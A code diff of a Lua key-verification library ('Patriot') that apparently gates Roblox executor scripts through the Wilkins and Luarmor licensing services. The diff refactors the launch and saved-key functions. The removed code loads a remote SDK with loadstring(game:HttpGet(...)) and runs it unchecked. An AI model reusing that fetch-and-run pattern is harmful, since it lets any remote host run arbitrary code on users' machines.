-                if Patriot.Options.KeylessUI == false then
-                    handleKeylessSkip()
-                    task.spawn(function()
-                        while Wilkins.isConnected() do task.wait(5) end
-                    end)
-                    return
-                end
-                BuildKeylessUI()
-                while not getgenv().SCRIPT_KEY do task.wait(0.1) end
-                task.spawn(function()
-                    while Wilkins.isConnected() do task.wait(5) end
-                end)
-                return
-            end
-        elseif Patriot.Options.Keyless == true then
-            if Patriot.Options.KeylessUI == false then
-                handleKeylessSkip()
-                task.spawn(function()
-                    while Wilkins.isConnected() do task.wait(5) end
-                end)
-                return
-            end
-            BuildKeylessUI()
-            while not getgenv().SCRIPT_KEY do task.wait(0.1) end
-            task.spawn(function()
-                while Wilkins.isConnected() do task.wait(5) end
-            end)
-            return
-        end
-
-        if Patriot.Storage.AutoLoad then
-            local savedKey = Wilkins.loadSavedKey() or loadKey()
-            if savedKey and savedKey ~= "" then
-                Patriot:Notify("Checking", "Validating saved key...", 2, "shield")
-                task.wait(0.5)
-                local result = Wilkins.validate(savedKey)
-                if result and result.success then
-                    getgenv().SCRIPT_KEY = savedKey
-                    Patriot:Notify("Welcome Back", "Key validated!", 2, "success")
-                    task.spawn(function()
-                        while Wilkins.isConnected() do task.wait(5) end
-                    end)
-                    if Patriot.Callbacks.OnSuccess then Patriot.Callbacks.OnSuccess() end
-                    return
-                else
-                    Wilkins.clearSavedKey()
-                    clearKey()
-                    Patriot:Notify("Expired", "Saved key is no longer valid", 3, "warning")
-                    task.wait(1)
-                end
-            end
-        end
-
-        BuildKeyUI()
-        while not getgenv().SCRIPT_KEY do task.wait(0.1) end
-        
-        task.spawn(function()
-            while Internal.Wilkins and Internal.Wilkins.isConnected() do
-                task.wait(5)
-            end
-        end)
-    end)
+    return launchOnce(setupWilkins, config, "_Wilkins_" .. scopePart(config.serviceId))
 end
 
 function Patriot:LaunchLuarmor(config)
     assert(config and config.scriptId, "Config required: scriptId")
-    Internal.IsJunkieMode = false
-    Internal.IsWilkinsMode = false
-    Internal.IsLuarmorMode = true
-    local existingKey = getgenv().SCRIPT_KEY
-    if existingKey and existingKey ~= "" then
-        Patriot:Notify("Executed", "Script loaded successfully!", 2, "success")
-        if Patriot.Callbacks.OnSuccess then Patriot.Callbacks.OnSuccess() end
-        return
-    end
-    getgenv().PatriotClosed = false
-    EnsureIconsReady(function()
-       
-        local success, api = pcall(function()
-            return loadstring(game:HttpGet("https://sdkapi-public.luarmor.net/library.lua"))()
-        end)
-        if not success or not api then
-            Patriot:Notify("Error", "Failed to load Luarmor SDK", 5, "error")
-            return
-        end
-        
-        api.script_id = config.scriptId
-        Internal.Luarmor = api
-
-     
-        if Patriot.Links.GetKey == "" then
-            pcall(function()
-                local info = api.copy_get_key_url and api.copy_get_key_url()
-                if info and info.url then
-                    Patriot.Links.GetKey = info.url
-                end
-            end)
-        end
-
-     
-        Internal.ValidateFunction = function(key)
-            local status = api.check_key(key)
-            if status and status.code == "KEY_VALID" then
-                return {valid = true}
-            else
-                local errorMap = {
-                    KEY_INCORRECT = "Key is wrong or deleted",
-                    KEY_HWID_LOCKED = "Key linked to different HWID",
-                    KEY_EXPIRED = "Key has expired",
-                    KEY_BLACKLISTED = "Key is blacklisted",
-                    KEY_EMPTY = "Key is empty",
-                    KEY_TOO_SHORT = "Key is too short",
-                    SCRIPT_NOT_FOUND = "Script not found",
-                    SCRIPT_DISABLED = "Script is disabled",
-                    RATE_LIMITED = "Rate limited, try again later",
-                    ERROR = "Unknown error"
-                }
-                local errCode = status and status.code or "ERROR"
-                local errMsg = errorMap[errCode] or (status and status.message) or "Unknown error"
-                return {valid = false, error = errCode, message = errMsg}
-            end
-        end
-
-        
-        if Patriot.Options.Keyless == nil then
-            local keylessStatus = api.check_key("KEYLESS")
-            if keylessStatus and keylessStatus.code == "KEY_VALID" then
-                if Patriot.Options.KeylessUI == false then
-                    handleKeylessSkip()
-                    return
-                end
-                BuildKeylessUI()
-                while not getgenv().SCRIPT_KEY do task.wait(0.1) end
-                return
-            end
-        elseif Patriot.Options.Keyless == true then
-            if Patriot.Options.KeylessUI == false then
-                handleKeylessSkip()
-                return
-            end
-            BuildKeylessUI()
-            while not getgenv().SCRIPT_KEY do task.wait(0.1) end
-            return
-        end
-
-     
-        if Patriot.Storage.AutoLoad then
-            local savedKey = loadKey()
-            if savedKey and savedKey ~= "" then
-                Patriot:Notify("Checking", "Validating saved key...", 2, "shield")
-                task.wait(0.5)
-                local status = api.check_key(savedKey)
-                if status and status.code == "KEY_VALID" then
-                    getgenv().SCRIPT_KEY = savedKey
-                    Patriot:Notify("Welcome Back", "Key validated!", 2, "success")
-                    if Patriot.Callbacks.OnSuccess then Patriot.Callbacks.OnSuccess() end
-                    return
-                else
-                    clearKey()
-                    Patriot:Notify("Expired", "Saved key is no longer valid", 3, "warning")
-                    task.wait(1)
-                end
-            end
-        end
-
-      
-        BuildKeyUI()
-        while not getgenv().SCRIPT_KEY do task.wait(0.1) end
-    end)
+    return launchOnce(setupLuarmor, config, "_Luarmor_" .. scopePart(config.scriptId))
 end
 
 function Patriot:GetSavedKey()
-    if Internal.IsWilkinsMode and Internal.Wilkins then
-        return Internal.Wilkins.loadSavedKey() or loadKey()
+    if Internal.Wilkins and type(Internal.Wilkins.loadSavedKey) == "function" then
+        local ok, key = pcall(Internal.Wilkins.loadSavedKey)
+        if ok and type(key) == "string" and key ~= "" then return key end
     end
     return loadKey()
 end
 
 function Patriot:ClearSavedKey()
-    if Internal.IsWilkinsMode and Internal.Wilkins then
-        Internal.Wilkins.clearSavedKey()
+    if Internal.Wilkins and type(Internal.Wilkins.clearSavedKey) == "function" then
+        pcall(Internal.Wilkins.clearSavedKey)
     end
     return clearKey()
 end
 
-getgenv().Patriot = Patriot
 return Patriot
